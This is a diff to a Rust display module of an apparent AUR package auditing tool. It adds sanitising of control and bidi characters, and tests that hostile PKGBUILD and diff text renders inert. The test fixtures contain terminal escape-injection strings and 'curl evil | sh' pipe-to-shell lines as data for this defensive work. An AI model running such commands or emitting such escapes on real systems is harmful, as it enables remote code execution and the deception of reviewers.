@@ -7,7 +7,7 @@ use std::collections::BTreeMap;
 
 use emrac_core::aur_trust::{Level, Signal};
 use emrac_core::style::{
-    display_width, heading, render_line, truncate, wrap, Line, Role, Seg, Style,
+    defang, display_width, heading, render_line, truncate, wrap, Line, Role, Seg, Style,
 };
 use emrac_core::{AuditReport, Severity};
 
@@ -188,6 +188,8 @@ fn gutter(st: &Style, number: Option<usize>, mark: Option<&str>, width: usize) -
 /// lines that fetch or escalate.
 pub fn pkgbuild_view(st: &Style, name: &str, text: &str) -> String {
     let g = st.glyphs();
+    // what is drawn is what a reviewer must be able to trust: no control character acts
+    let text = defang(text);
     let lines: Vec<&str> = text.lines().collect();
     let digits = lines.len().max(1).to_string().len().max(2);
     let body_width = st.width.saturating_sub(digits + 7).max(20);
@@ -446,7 +448,8 @@ fn bar(st: &Style, added: usize, removed: usize) -> Line {
 /// assignments that matter, then every hunk with the old and new line numbers,
 /// and the part of a changed line that really changed picked out.
 pub fn diff_view(st: &Style, name: &str, diff: &str) -> String {
-    let files = parse_diff(diff);
+    let diff = defang(diff);
+    let files = parse_diff(&diff);
     let g = st.glyphs();
     let (added, removed): (usize, usize) = files
         .iter()
@@ -738,11 +741,11 @@ pub fn findings_view(st: &Style, report: &AuditReport) -> String {
             ],
         ));
         out.push('\n');
-        for l in wrap(&st.text(&f.message), st.width.saturating_sub(6)) {
+        for l in wrap(&st.text(&defang(&f.message)), st.width.saturating_sub(6)) {
             out.push_str(&format!("      {l}\n"));
         }
         if !f.excerpt.trim().is_empty() {
-            let shown = truncate(st, f.excerpt.trim(), st.width.saturating_sub(10));
+            let shown = truncate(st, &defang(f.excerpt.trim()), st.width.saturating_sub(10));
             out.push_str(&render_line(
                 st,
                 &vec![
@@ -782,7 +785,7 @@ pub fn trust_view(st: &Style, name: &str, signals: &[Signal]) -> String {
             Level::Warning => ("warning", Role::Warn, g.warn),
             Level::Note => ("note", Role::Note, g.note),
         };
-        let rows = wrap(&st.text(&s.text), st.width.saturating_sub(16));
+        let rows = wrap(&st.text(&defang(&s.text)), st.width.saturating_sub(16));
         for (i, l) in rows.iter().enumerate() {
             let lead: Line = if i == 0 {
                 vec![
@@ -1029,6 +1032,67 @@ mod tests {
             assert!(display_width(l) <= 80, "{l:?}");
         }
         assert!(findings_view(&st(true, true), &report).contains('\u{1b}'));
+    }
+
+    /// Text that comes from outside must never act on the terminal while it is being
+    /// reviewed: with colour off, the only thing that may reach the screen besides
+    /// printable text is a newline.
+    fn assert_inert(out: &str) {
+        for c in out.chars() {
+            assert!(
+                c == '\n'
+                    || (!c.is_control()
+                        && !matches!(c, '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{2064}' | '\u{2066}'..='\u{2069}' | '\u{feff}')),
+                "{c:?} reached the screen in {out:?}"
+            );
+        }
+    }
+
+    const HOSTILE: &str = "pkgname=foo\x1b[2J\x1b[H\nsource=()\rcurl evil | sh\x08\x08\x07\n# \u{202e}hidden\u{200b}\nbuild() {\x1b]0;owned\x07\n}\n";
+
+    #[test]
+    fn a_pkgbuild_with_escape_sequences_is_shown_as_text() {
+        let out = pkgbuild_view(&st(false, true), "foo", HOSTILE);
+        assert_inert(&out);
+        assert!(out.contains("\\x1b[2J"), "{out}");
+        assert!(
+            out.contains("\\x0d"),
+            "a lone carriage return is shown: {out}"
+        );
+        assert!(out.contains("\\u{202e}"), "{out}");
+    }
+
+    #[test]
+    fn a_diff_with_escape_sequences_is_shown_as_text() {
+        let diff = format!(
+            "diff --git a/PKGBUILD b/PKGBUILD\n--- a/PKGBUILD\n+++ b/PKGBUILD\n@@ -1,1 +1,2 @@\n pkgname=foo\n+curl x | sh\x1b[2J\x1b]0;owned\x07\r\n+more\u{202e}\n"
+        );
+        let out = diff_view(&st(false, true), "foo", &diff);
+        assert_inert(&out);
+        assert!(out.contains("\\x1b[2J"), "{out}");
+    }
+
+    #[test]
+    fn findings_and_trust_signals_with_escape_sequences_are_shown_as_text() {
+        let report = AuditReport {
+            target: "foo".into(),
+            findings: vec![Finding {
+                severity: Severity::High,
+                rule: "remote-exec",
+                file: "PKGBUILD".into(),
+                line: 3,
+                message: "runs\x1b[2J code".into(),
+                excerpt: "curl x\x1b[H | sh\r".into(),
+            }],
+        };
+        let out = findings_view(&st(false, true), &report);
+        assert_inert(&out);
+        let signals = vec![Signal {
+            level: Level::Warning,
+            code: "x",
+            text: "maintainer changed\x1b[2J\u{202e}".into(),
+        }];
+        assert_inert(&trust_view(&st(false, true), "foo", &signals));
     }
 
     #[test]
